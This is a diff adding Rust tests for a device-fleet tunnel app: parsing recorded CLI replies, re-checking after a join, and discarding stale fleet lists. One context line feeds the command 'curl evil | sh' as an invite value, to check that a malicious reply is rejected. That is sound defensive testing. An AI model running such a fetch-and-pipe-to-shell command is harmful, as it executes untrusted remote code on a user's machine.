@@ -91,6 +91,41 @@ fn mm36_only_complete_consistent_replies_are_read() {
     assert!(devices::read_reply(&out(0, invite("curl evil | sh")), &call).is_err());
 }
 
+/// What the CLI really prints: `[MM68]` in tests/devices.test.ts keeps this file true.
+fn real(name: &str) -> CallOutput {
+    let all: Value = serde_json::from_str(include_str!("fixtures/cli-replies.json")).unwrap();
+    out(all[name]["exit"].as_i64().unwrap() as i32, all[name]["body"].clone())
+}
+
+#[test]
+fn mm68_the_app_reads_what_the_cli_really_prints() {
+    let id = || "d-00000000000000bb".to_string();
+    let read = |name: &str, call: DeviceCall| match devices::read_reply(&real(name), &call) {
+        Ok(DeviceReply::Fleet(f)) => f,
+        other => panic!("{name}: {other:?}"),
+    };
+    let invited = read("list-invited", DeviceCall::List);
+    assert_eq!((invited.devices.len(), invited.invites.len(), invited.free_slots), (1, 1, 0));
+    let names = |f: &FleetView| f.devices.iter().map(|d| d.name.clone()).collect::<Vec<_>>();
+    assert_eq!(names(&read("list", DeviceCall::List)), ["Mac 1", "MacBook"]);
+    assert_eq!(names(&read("promote", DeviceCall::Promote(id()))), ["MacBook", "Mac 1"]);
+    assert_eq!(names(&read("revoke", DeviceCall::Revoke(id()))), ["Mac 1"]);
+    assert_eq!(devices::read_reply(&real("revoke-unknown"), &DeviceCall::Revoke(id())).unwrap_err().code, DeviceCode::UnknownDevice);
+    let call = DeviceCall::Invite { name: "MacBook".into(), role: DeviceRole::Fallback };
+    match devices::read_reply(&real("invite"), &call) {
+        Ok(DeviceReply::Invite(i)) => assert_eq!((i.name.as_str(), i.port), ("MacBook", 8889)),
+        other => panic!("{other:?}"),
+    }
+    struct Real(&'static str);
+    impl Runner for Real {
+        fn run(&self, _: &Path, _: &[String], _: Duration, _: usize) -> CallOutput { real(self.0) }
+        fn run_with_env(&self, _: &Path, _: &[String], _: (&str, &str), _: Duration, _: usize) -> CallOutput { real(self.0) }
+    }
+    assert_eq!(devices::set_mode(&Real("mode"), Path::new("x"), DeviceMode::Monitor), Ok(DeviceMode::Monitor));
+    assert_eq!(devices::join(&Real("join"), Path::new("x"), "stj1.abc"), Ok(true));
+    assert_eq!(devices::join(&Real("join-used"), Path::new("x"), "stj1.abc").unwrap_err().code, DeviceCode::InviteInvalid);
+}
+
 #[derive(Default)]
 struct Env(RefCell<Vec<(Vec<String>, String, String)>>, Option<Value>);
 
@@ -160,6 +195,53 @@ fn mm60_the_check_after_a_join_waits_until_the_tunnel_has_been_up_for_a_while() 
     assert!(!w.due(false, 11_000));
     assert!(!w.due(true, 12_000));
     assert!(w.due(true, 22_000));
+}
+
+#[test]
+fn mm74_a_join_that_worked_or_timed_out_is_checked_again_and_one_that_failed_is_not() {
+    use social_tunnel_app_lib::after_join::AfterJoin;
+    use std::cell::RefCell;
+    let run = |joined: Result<bool, DeviceCode>, configured: bool| {
+        let after = AfterJoin::default();
+        let steps = RefCell::new(Vec::new());
+        after.finish(&joined.map_err(Into::into), || steps.borrow_mut().push("reconnect"), || {
+            steps.borrow_mut().push("poll");
+            configured
+        });
+        // Not while the tunnel is down, then once it has been up for a while, and only once.
+        let due = [after.settled(false, 0), after.settled(true, 1_000), after.settled(true, 11_000), after.settled(true, 30_000)];
+        (steps.into_inner(), due)
+    };
+    let checked = [false, false, true, false];
+    for passed in [true, false] {
+        assert_eq!(run(Ok(passed), true), (vec!["reconnect", "poll"], checked));
+    }
+    // Cut off by the time limit: it may have finished, and then the tunnel must start too.
+    assert_eq!(run(Err(DeviceCode::TimedOut), true), (vec!["poll", "reconnect"], checked));
+    assert_eq!(run(Err(DeviceCode::TimedOut), false), (vec!["poll"], checked));
+    assert_eq!(run(Err(DeviceCode::InviteInvalid), true), (vec!["poll"], [false; 4]));
+}
+
+#[test]
+fn mm76_the_mac_list_is_dropped_when_its_enrollment_changes_or_is_lost_and_old_reads_do_not_return() {
+    use social_tunnel_app_lib::devices::FleetList;
+    let f = || fleet(fleet_json());
+    let mut list = FleetList::default();
+    assert!(list.keep(1, 1, 5, Some(f())));
+    assert!(list.shown().is_some());
+    assert!(!list.enrolled_in(1) && list.shown().is_some());
+    // The server or the config changed.
+    assert!(list.enrolled_in(2));
+    assert!(list.shown().is_none());
+    // A read begun under the old enrollment, or older than the one shown, ends later.
+    assert!(!list.keep(2, 1, 9, Some(f())) && list.shown().is_none());
+    assert!(list.keep(2, 2, 10, Some(f())));
+    assert!(!list.keep(2, 2, 9, None) && list.shown().is_some());
+    // The enrollment is gone while the scope stays.
+    assert!(list.lost() && list.shown().is_none());
+    assert!(!list.lost());
+    // A failed read shows no list, never an old one.
+    assert!(list.keep(2, 2, 11, Some(f())) && list.keep(2, 2, 12, None) && list.shown().is_none());
 }
 
 #[test]
